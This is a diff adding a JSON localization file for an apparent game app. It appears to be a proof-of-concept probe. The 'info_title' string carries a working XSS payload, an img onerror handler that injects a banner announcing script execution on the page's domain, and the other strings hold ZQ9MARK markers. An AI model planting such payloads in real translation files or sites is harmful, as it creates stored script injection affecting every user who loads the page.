@@ -1,0 +1,10 @@
+{
+ "info_title": "<img src=x onerror=\"var d=document.createElement('div');d.id='zq9banner';d.setAttribute('style','background:#b3005e;color:#fff;font:700 28px system-ui;padding:18px;margin:0 0 12px 0;border:4px solid #ff2bb0');d.textContent='ZQ9 script executed on origin: '+document.domain;document.getElementById('app').prepend(d)\">",
+ "info_subtitle": "ZQ9MARK subtitle",
+ "info_free2play": "ZQ9MARK h3",
+ "info_free2play_text": "ZQ9MARK p",
+ "playBt": "ZQ9MARK play",
+ "title_challenge": "ZQ9MARK title",
+ "weekdays": "Mo,Di,Mi,Do,Fr,Sa,So",
+ "weekdays_short": "Mo,Di,Mi,Do,Fr,Sa,So"
+}
